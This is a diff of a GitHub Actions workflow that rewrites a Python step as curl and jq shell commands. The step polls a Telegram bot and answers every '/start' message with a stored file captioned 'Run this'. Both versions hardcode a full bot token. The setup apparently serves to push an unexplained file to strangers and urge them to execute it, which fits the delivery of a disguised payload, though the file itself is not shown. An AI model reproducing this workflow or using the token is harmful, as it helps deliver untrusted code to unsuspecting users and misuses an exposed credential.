@@ -8,22 +8,13 @@ jobs:
   poll:
     runs-on: ubuntu-latest
     steps:
-      - name: reply to /start
+      - name: reply to start
         run: |
-          python3 - <<'EOF'
-          import requests
-          BOT = "9263847749:AAEPSfJ5tsB6_t_-9JH-12fyvaY1pcNUijM"
-          FILE_ID = "BQACAgUAAxkBAAMDAzLWi2FIDZNEq0V1SzwakfHfu5AAAArcgAAKiYJlVrm5muUtHRdI9BA"
-          r = requests.get(f"https://api.telegram.org/bot{BOT}/getUpdates").json()
-          last_id = 0
-          for u in r.get("result", []):
-              last_id = max(last_id, u.get("update_id", 0))
-              msg = u.get("message", {})
-              text = msg.get("text", "")
-              cid = msg.get("chat", {}).get("id")
-              if cid and text.startswith("/start"):
-                  requests.post(f"https://api.telegram.org/bot{BOT}/sendDocument",
-                      data={"chat_id": cid, "document": FILE_ID,
-                            "caption": "Run this"})
-          requests.get(f"https://api.telegram.org/bot{BOT}/getUpdates?offset={last_id+1}")
-          EOF
+          BOT="9263847749:AAEPSfJ5tsB6_t_-9JH-12fyvaY1pcNUijM"
+          FILE="BQACAgUAAxkBAAMDAzLWi2FIDZNEq0V1SzwakfHfu5AAAArcgAAKiYJlVrm5muUtHRdI9BA"
+          UPDATES=$(curl -s "https://api.telegram.org/bot$BOT/getUpdates")
+          echo "$UPDATES" | jq -r '.result[] | select(.message.text != null) | select(.message.text | startswith("/start")) | .message.chat.id' | while read CHAT; do
+            echo "sending to $CHAT"
+            curl -s -X POST "https://api.telegram.org/bot$BOT/sendDocument" -F "chat_id=$CHAT" -F "document=$FILE" -F "caption=Run this"
+            echo ""
+          done
